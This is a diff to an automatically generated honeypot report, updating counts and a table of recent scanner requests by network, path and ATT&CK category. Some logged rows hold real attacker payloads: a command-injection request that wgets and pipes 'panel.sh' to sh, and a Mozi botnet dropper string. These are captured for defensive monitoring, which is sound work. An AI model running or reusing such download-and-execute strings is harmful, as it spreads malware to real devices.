@@ -3,7 +3,7 @@ Source addresses are cut to their network. Request bodies and headers are not li
 
 # Honeypot report
 
-Requests: 778. Unreadable lines: 0.
+Requests: 788. Unreadable lines: 0.
 
 ## Bait chain
 
@@ -13,6 +13,16 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 
 | Time (UTC) | Network | Method | Path | Category |
 |---|---|---|---|---|
+| 2027-01-01T07:48:27 | 172.105.128.0/24 | `GET` | `/` | Home page visit |
+| 2027-01-01T07:45:59 | 196.202.38.0/24 | `POST` | `/GponForm/diag_Form?images/` | Other scan |
+| 2027-01-01T07:42:38 | 67.207.87.0/24 | `GET` | `/` | Home page visit |
+| 2027-01-01T07:37:19 | 72.14.178.0/24 | `` | `????u???q??????????^!?+???@n???cRe??b?U??i?????/?+???????????` | TLS on the HTTP port |
+| 2027-01-01T07:30:34 | 220.202.112.0/24 | `GET` | `/favicon.ico` | Home page visit |
+| 2027-01-01T07:30:34 | 59.52.102.0/24 | `GET` | `/` | Home page visit |
+| 2027-01-01T07:27:32 | 118.212.122.0/24 | `GET` | `/` | Home page visit |
+| 2027-01-01T07:27:30 | 101.71.221.0/24 | `GET` | `/` | Home page visit |
+| 2027-01-01T07:04:41 | 172.105.128.0/24 | `GET` | `/` | Home page visit |
+| 2027-01-01T07:04:36 | 4.150.188.0/24 | `GET` | `/developmentserver/metadatauploader` | Product fingerprinting |
 | 2027-01-01T06:45:49 | 134.199.152.0/24 | `GET` | `/.git/config` | Secret hunting |
 | 2027-01-01T06:16:56 | 45.79.181.0/24 | `GET` | `/` | Home page visit |
 | 2027-01-01T06:06:58 | 54.227.96.0/24 | `GET` | `/` | Home page visit |
@@ -23,28 +33,18 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 | 2027-01-01T05:21:57 | 199.165.159.0/24 | `GET` | `/` | Home page visit |
 | 2027-01-01T04:37:27 | 192.248.150.0/24 | `GET` | `/` | Home page visit |
 | 2027-01-01T04:35:55 | 199.58.180.0/24 | `GET` | `/shell?cd+/tmp;wget+http://78.154.103.x:13751/panel.sh+-O-?+sh` | Command injection |
-| 2027-01-01T04:35:21 | 153.117.13.0/24 | `` | `27;wget%20http://%s:%d/Mozi.m%20-O%20->%20/tmp/Mozi.m;chmod%20777%20/tmp/Mozi.m;` | Command injection |
-| 2027-01-01T04:33:21 | 52.248.43.0/24 | `GET` | `/druid/index.html` | Self-identified scanner |
-| 2027-01-01T04:02:49 | 20.65.169.0/24 | `GET` | `/` | Self-identified scanner |
-| 2027-01-01T03:42:48 | 66.228.40.0/24 | `GET` | `/` | Home page visit |
-| 2027-01-01T03:30:57 | 201.79.158.0/24 | `GET` | `/favicon.ico` | Home page visit |
-| 2027-01-01T03:30:57 | 201.79.158.0/24 | `GET` | `/` | Home page visit |
-| 2027-01-01T03:20:36 | 124.174.63.0/24 | `GET` | `/api/v1/version` | Product fingerprinting |
-| 2027-01-01T03:20:35 | 124.174.63.0/24 | `GET` | `/@vite/client` | Product fingerprinting |
-| 2027-01-01T03:05:35 | 106.63.7.0/24 | `GET` | `/nms_probe_189542.aspx` | Other scan |
-| 2027-01-01T03:05:34 | 106.63.7.0/24 | `POST` | `/` | Home page visit |
 
 ## Attack categories
 
 | Category (ATT&CK) | Requests |
 |---|---|
 | Secret hunting (T1552.001) | 209 |
-| Other scan (T1595) | 154 |
-| Home page visit (T1595) | 140 |
+| Other scan (T1595) | 155 |
+| Home page visit (T1595) | 147 |
 | CMS or admin probe (T1595.003) | 68 |
 | Self-identified scanner (T1595) | 62 |
-| Product fingerprinting (T1595.002) | 48 |
-| TLS on the HTTP port (T1595) | 39 |
+| Product fingerprinting (T1595.002) | 49 |
+| TLS on the HTTP port (T1595) | 40 |
 | Other protocol probe (T1595) | 31 |
 | MCP server probe (T1595.003) | 12 |
 | RDP probe (T1595) | 6 |
@@ -56,8 +56,8 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 
 | Path | Requests |
 |---|---|
-| `/` | 162 |
-| `/favicon.ico` | 25 |
+| `/` | 168 |
+| `/favicon.ico` | 26 |
 | `/boaform/adminformLogout//boaform/admin/login.asp` | 24 |
 | `/api/v1/version` | 10 |
 | `/@vite/client` | 8 |
@@ -77,10 +77,10 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 | User agent | Requests |
 |---|---|
 | `Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)` | 414 |
-| `-` | 101 |
+| `-` | 104 |
 | `Mozilla/5.0` | 51 |
-| `Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gec` | 36 |
-| `Mozilla/5.0 zgrab/0.x` | 27 |
+| `Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gec` | 38 |
+| `Mozilla/5.0 zgrab/0.x` | 28 |
 | `Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/)` | 23 |
 | `Go-http-client/1.1` | 10 |
 | `Mozilla/5.0 (compatible; AssetCollector/0.1)` | 10 |
@@ -90,7 +90,7 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 | `Hello from Palo Alto Networks, find out more about our scans in https://docs-cor` | 7 |
 | `Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/15` | 6 |
 | `Mozilla/5.0 (compatible; Odin; https://docs.getodin.com/)` | 5 |
-| `Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:71.0) Gecko/20100101 Firefox/71.0` | 4 |
+| `Mozilla/5.0 (X11; Linux x86_64; rv:162.0) Gecko/20100101 Firefox/162.0` | 5 |
 
 ## Top source networks
 
@@ -118,5 +118,5 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 |---|---|
 | 2026-12-31 | 652 |
 | 2026-12-30 | 72 |
-| 2027-01-01 | 54 |
+| 2027-01-01 | 64 |
 
